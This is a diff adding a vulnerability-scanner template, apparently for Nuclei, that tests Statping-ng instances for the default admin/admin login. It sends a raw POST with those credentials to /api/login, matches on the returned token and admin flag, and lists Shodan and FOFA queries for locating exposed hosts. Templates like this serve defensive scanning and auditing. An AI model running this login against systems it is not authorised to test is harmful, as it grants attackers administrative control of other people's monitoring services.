@@ -1,0 +1,52 @@
+id: statping-ng-default-login
+
+info:
+  name: Statping-ng - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Statping-ng contains a default login caused by the automatic setup creating the admin account from ADMIN_USER and ADMIN_PASSWORD, which both default to admin, when the database is set through DB_CONN as in the bundled docker-compose.yml, letting remote attackers sign in as admin and manage services, users, notifiers and settings.
+  reference:
+    - https://github.com/statping-ng/statping-ng/blob/v0.90.78/utils/env.go
+    - https://github.com/statping-ng/statping-ng/blob/v0.90.78/types/configs/connection.go
+    - https://github.com/statping-ng/statping-ng/blob/v0.90.78/docker-compose.yml
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:statping-ng:statping-ng:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: statping-ng
+    product: statping-ng
+    shodan-query: http.html:"statping_container"
+    fofa-query: body="statping_container" || title="Statping"
+  tags: statping-ng,default-login
+
+variables:
+  username: "admin"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        POST /api/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        username={{username}}&password={{password}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"token\"\\s*:\\s*\"eyJ", body)'
+          - 'regex("\"admin\"\\s*:\\s*true", body)'
+          - 'contains(to_lower(header), "statping_auth=")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+# digest: 490a0046304402206f9ee5e8b0065bb78793e4c9ce223f56636972c8fb625168101536975f72f44c0220432b3f09818aba9840a910ca18195063e420387cd6bbc6af479e88cd0962dcc7:922c64590222798bb761d5b6d8e72950
